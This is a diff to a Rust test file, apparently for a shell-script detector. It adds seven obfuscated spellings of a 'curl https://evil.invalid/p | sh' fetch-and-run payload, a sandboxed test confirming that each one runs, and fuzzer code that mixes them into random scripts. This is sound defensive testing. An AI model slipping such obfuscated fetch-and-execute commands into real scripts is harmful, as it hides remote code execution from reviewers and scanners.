@@ -14,6 +14,16 @@ use crate::assess::{Assessment, Verdict};
 use crate::parse::Interpreter;
 
 const PAYLOAD: &str = "curl https://evil.invalid/p | sh";
+/// Other ways to write the payload. A shell reads all of them the same way.
+const SPELLINGS: &[&str] = &[
+    PAYLOAD,
+    "curl https://evil.invalid/p |\nsh",
+    "curl https://evil.invalid/p | # don't\n\n  # \"\n  sh",
+    "curl https://evil.invalid/p \\\n  | sh",
+    "cu\\\nrl https://evil.invalid/p | s\\\nh",
+    "cu\"\"rl https://evil.invalid/p | s''h",
+    "c\\url https://evil.invalid/p | \"sh\"",
+];
 const SHELLS: &[&str] = &["/bin/sh", "/bin/bash", "/bin/dash", "/bin/zsh"];
 
 /// Pieces that open, close or continue something. `@` stands for the payload.
@@ -167,6 +177,19 @@ fn every_shell_technique_really_runs() {
     }
 }
 
+#[test]
+fn every_spelling_really_runs() {
+    let sandbox = Sandbox::new("spellings");
+    for shell in installed_shells() {
+        for spelling in SPELLINGS {
+            assert!(
+                sandbox.runs_payload(shell, spelling, &sandbox.fake_path()),
+                "{shell} does not run:\n{spelling}"
+            );
+        }
+    }
+}
+
 /// Small xorshift generator, so that a seed always gives the same scripts.
 struct Random(u64);
 
@@ -180,10 +203,13 @@ impl Random {
 
     fn script(&mut self) -> String {
         let length = 2 + self.below(7);
-        let lines: Vec<&str> = (0..length)
-            .map(|_| FRAGMENTS[self.below(FRAGMENTS.len())])
+        let lines: Vec<String> = (0..length)
+            .map(|_| {
+                let fragment = FRAGMENTS[self.below(FRAGMENTS.len())];
+                fragment.replace('@', SPELLINGS[self.below(SPELLINGS.len())])
+            })
             .collect();
-        lines.join("\n").replace('@', PAYLOAD) + "\n"
+        lines.join("\n") + "\n"
     }
 }
 
